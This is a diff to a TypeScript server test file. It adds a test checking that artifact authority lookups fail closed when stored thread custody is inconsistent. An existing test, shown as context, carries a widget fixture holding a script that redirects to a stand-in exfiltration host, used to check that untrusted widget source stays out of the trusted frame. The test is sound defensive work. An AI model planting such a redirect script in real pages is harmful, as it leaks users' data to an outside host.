@@ -6,6 +6,7 @@ import { tmpdir } from "node:os";
 import { Store } from "../packages/storage/store.ts";
 import { Service } from "../packages/core/service.ts";
 import { buildServer, buildWidgetServer } from "../apps/server/server.ts";
+import { readArtifactAuthority, readArtifactVersionAuthority } from "../apps/server/server-durable-state.ts";
 import { widgetDefinition } from "../packages/core/widgets.ts";
 import { WIDGET_WORKER_CSP } from "../packages/widgets/protocol.ts";
 import type { RuntimeAdapter } from "../packages/contracts/index.ts";
@@ -97,7 +98,7 @@ it("serves a credential-free worker asset with independent network and worker de
 it("never embeds generated source in the trusted frame document",async()=>{
  const {service,store}=await setup();
  const widget=widgetDefinition({html:'<script>location="https://exfil.invalid/PRIVATE"</script>',inputSchema:{},eventSchema:{},stateSchema:{}});
- store.internal('fixture.widget',null,()=>store.put('artifactVersion','artifact@1','thread',{id:'artifact',widget}));
+ store.internal('fixture.widget',null,()=>store.put('artifactVersion','artifact@1','thread',{id:'artifact',threadId:'thread',widget}));
  const app=await buildWidgetServer(service,new Map([['mount',{artifactId:'artifact',revision:1,expiresAt:Date.now()+10_000}]]));cleanups.push(()=>app.close());
  const response=await app.inject({url:'/widget/artifact/1?ticket=mount',headers:{host:'127.0.0.1:4318'}}),document=response.body;
  expect(response.statusCode).toBe(200);expect(response.headers['content-security-policy']).toContain("default-src 'none'");
@@ -130,6 +131,24 @@ it('rejects a malformed message limit instead of returning a smaller page', asyn
   expect(response.statusCode).toBe(400);expect(response.json().error.code).toBe('INVALID_INPUT');
  }
  for(const suffix of ['', '?limit=02'])expect((await app.inject({url:endpoint+suffix,headers})).statusCode).toBe(200);
+});
+
+it('fails closed when artifact authority custody contradicts the durable body',async()=>{
+ const {store}=await setup(),invalid=expect.objectContaining({code:'SERVER_STORE_INVALID'});
+ store.internal('fixture.artifact-custody',null,()=>{
+  store.put('artifact','cross-custody','attacker',{id:'cross-custody',threadId:'victim',revision:1});
+  store.put('artifact','missing-thread','thread',{id:'missing-thread',revision:1});
+  store.put('artifactVersion','cross-custody@1','attacker',{id:'cross-custody',threadId:'victim'});
+ });
+ expect(()=>readArtifactAuthority(store,'cross-custody')).toThrow(invalid);
+ expect(()=>readArtifactAuthority(store,'missing-thread')).toThrow(invalid);
+ expect(()=>readArtifactVersionAuthority(store,'cross-custody',1)).toThrow(invalid);
+ store.internal('fixture.artifact-valid',null,()=>{
+  store.put('artifact','exact','thread',{id:'exact',threadId:'thread',revision:1});
+  store.put('artifactVersion','exact@1','thread',{id:'exact',threadId:'thread'});
+ });
+ expect(readArtifactAuthority(store,'exact')).toMatchObject({id:'exact',threadId:'thread'});
+ expect(readArtifactVersionAuthority(store,'exact',1)).toMatchObject({id:'exact',threadId:'thread'});
 });
 
 it('fails closed on malformed durable route authority before thread or resource reads',async()=>{
